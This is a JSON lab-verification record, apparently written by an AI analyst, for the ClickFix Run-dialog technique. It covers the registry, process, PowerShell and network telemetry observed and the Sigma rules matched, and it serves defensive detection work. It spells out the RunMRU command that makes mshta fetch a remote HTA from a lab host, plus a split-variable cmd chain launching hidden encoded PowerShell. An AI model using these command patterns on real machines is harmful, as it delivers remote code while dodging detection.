@@ -1,0 +1,175 @@
+{
+  "scenario": {
+    "id": "clickfix-runmru-execution",
+    "name": "ClickFix RunMRU to mshta, split-variable cmd, and encoded PowerShell",
+    "kind": "technique-verification",
+    "summary": "A lab-modeled Run-dialog paste execution retrieved a benign HTA, which launched a split-variable command shell and encoded PowerShell staging chain."
+  },
+  "environment": {
+    "target": {
+      "hostname": "win10inv",
+      "vm_id": 120,
+      "operating_system": "Windows 10",
+      "build": "19045",
+      "ipv4": "192.168.1.70"
+    },
+    "payload_host": {
+      "hostname": "kali",
+      "ipv4": "192.168.4.50",
+      "port": 8080,
+      "purpose": "lab-internal benign payload host and sink"
+    },
+    "baseline_snapshot": "win_verify_baseline",
+    "network_scope": {
+      "lab_networks": [
+        "192.168.1.0/24",
+        "192.168.4.0/24"
+      ],
+      "public_destinations": false
+    },
+    "sensors": {
+      "sysmon": "verification-grade Sysmon (EID 1, 3, 5, 11, 12, 13, and 22 present)",
+      "powershell": "Script Block Logging EID 4104 and Module Logging EID 4103",
+      "security": "Security process creation EID 4688",
+      "nsm": "none; no Zeek or Suricata"
+    }
+  },
+  "tool": {
+    "name": "ClickFix",
+    "type": "technique",
+    "payloads": [
+      {
+        "name": "verify.hta",
+        "location": "http://192.168.4.50:8080/verify.hta",
+        "safety": "benign lab payload"
+      },
+      {
+        "name": "staged PowerShell response",
+        "location": "http://192.168.4.50:8080/stage2",
+        "safety": "benign marker-writing and lab sink payload"
+      }
+    ],
+    "operator_actions": [
+      "Hosted verify.hta, the staged PowerShell response, and sink endpoints on kali at 192.168.4.50:8080.",
+      "Used the Proxmox guest agent to run C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\lab\\victim-run.ps1 as NT AUTHORITY\\SYSTEM on win10inv.",
+      "The trigger script wrote RunMRU value a and MRUList, started C:\\Windows\\System32\\mshta.exe with the verify.hta URL, waited 14 seconds, and checked the two benign marker files."
+    ],
+    "run_window_utc": {
+      "start": "2026-12-10T12:38:52Z",
+      "end": "2026-12-10T12:39:07Z"
+    }
+  },
+  "observed_techniques": [
+    {
+      "attack_id": "T1204.002",
+      "name": "User Execution / malicious-paste step (track mapping)",
+      "exercise": "The SYSTEM trigger modeled the Run-dialog paste-and-enter action by writing the command into RunMRU and starting mshta; no human GUI paste was performed."
+    },
+    {
+      "attack_id": "T1218.005",
+      "name": "MSHTA",
+      "exercise": "mshta retrieved and ran a remote lab HTA, then spawned cmd.exe."
+    },
+    {
+      "attack_id": "T1059.001",
+      "name": "PowerShell",
+      "exercise": "cmd reconstructed the interpreter name from split variables and launched a hidden EncodedCommand that retrieved and invoked a second benign stage."
+    }
+  ],
+  "observed_signals": [
+    {
+      "dimension": "registry",
+      "signal": "Sysmon EID 13 set HKU\\.DEFAULT\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a to mshta http://192.168.4.50:8080/verify.hta\\1 and set MRUList to a."
+    },
+    {
+      "dimension": "process",
+      "signal": "Sysmon EID 1 and Security EID 4688 recorded mshta.exe -> cmd.exe with set x=pow, set y=ershell, CALL expansion, and EncodedCommand -> powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand."
+    },
+    {
+      "dimension": "network",
+      "signal": "Network dimension: endpoint EID 3/22 only, no NSM. Sysmon recorded mshta and PowerShell connections from 192.168.1.70 to lab-internal 192.168.4.50:8080 and a PowerShell DNS query for clickfix-stage3.lab; no HTTP headers or User-Agent were collected."
+    },
+    {
+      "dimension": "powershell",
+      "signal": "PowerShell EID 4104 decoded the trigger, encoded stage, and returned stage; EID 4103 logged parameter bindings including the RunMRU value, verify.hta URL, marker paths, and stage2 URI."
+    },
+    {
+      "dimension": "file",
+      "signal": "Sysmon EID 11 recorded the cached verify[1].hta and the benign clickfix-marker-1.txt and clickfix-marker-2.txt files."
+    }
+  ],
+  "evidence": [
+    {
+      "ref": "evidence/clickfix-telemetry.json",
+      "format": "JSON array of normalized Windows events",
+      "event_count": 128,
+      "time_range_utc": {
+        "first": "2026-12-10T12:38:52.9875946Z",
+        "last": "2026-12-10T12:39:07.1324744Z"
+      },
+      "shows": [
+        "RunMRU value and MRUList writes in Sysmon EID 13",
+        "mshta -> cmd(split variables) -> PowerShell EncodedCommand lineage in Sysmon EID 1 and Security EID 4688",
+        "endpoint connections and DNS in Sysmon EID 3 and 22",
+        "decoded PowerShell stages and module activity in EID 4104 and 4103",
+        "cached HTA and two benign marker files in Sysmon EID 11"
+      ]
+    }
+  ],
+  "sigma": [
+    {
+      "ref": "sigma/registry_set_clickfix_runmru_download.yml",
+      "tier": "primary",
+      "status": "experimental",
+      "telemetry_result": "observed match",
+      "provisional_precision": {
+        "fp_likelihood": "low",
+        "recommended_role": "alert",
+        "level": "high",
+        "basis": "Manual Run-dialog use of downloader or interpreter commands should be rare, but legitimate administrative paste-and-run activity and programmatic RunMRU writes remain possible."
+      }
+    },
+    {
+      "ref": "sigma/proc_creation_mshta_spawns_shell.yml",
+      "tier": "supporting",
+      "status": "experimental",
+      "telemetry_result": "observed match",
+      "provisional_precision": {
+        "fp_likelihood": "medium",
+        "recommended_role": "hunt",
+        "level": "medium",
+        "basis": "mshta spawning an interpreter is abnormal, but legitimate legacy HTA automation can use the same lineage."
+      }
+    },
+    {
+      "ref": "sigma/proc_creation_runmru_split_var_encoded_powershell.yml",
+      "tier": "supporting",
+      "status": "experimental",
+      "telemetry_result": "observed match",
+      "provisional_precision": {
+        "fp_likelihood": "medium",
+        "recommended_role": "hunt",
+        "level": "medium",
+        "basis": "The three-part obfuscation conjunction is specific but may occur in authorized security testing or unusual batch wrappers."
+      }
+    }
+  ],
+  "upstream": [
+    {
+      "source": "SigmaHQ/sigma master",
+      "rule_pattern": "proc_creation_win_mshta_http_*",
+      "coverage": "generic mshta.exe command line containing an HTTP(S) URL",
+      "disposition": "adopt-and-measure",
+      "local_duplicate_authored": false,
+      "verification_note": "The generic behavior was observed in local Sysmon EID 1, but upstream rule content was not fetched or tested during this offline authoring pass."
+    }
+  ],
+  "limitations": [
+    "One positive lab run only; provisional precision has not yet been measured against the clean corpus.",
+    "No NSM was available, so HTTP headers, mshta MSIE/Trident User-Agent, and packet-level URL features are not grounded in this evidence.",
+    "The Proxmox guest-agent trigger made PowerShell, not explorer.exe, the outer parent of mshta.",
+    "The trigger ran as SYSTEM and programmatically wrote HKU\\.DEFAULT RunMRU; a normal interactive run should use HKU\\<SID>, and this run does not prove a human paste action."
+  ],
+  "verified_at": "2026-12-10T12:39:07Z",
+  "verifier": "Codex (analyst21)"
+}
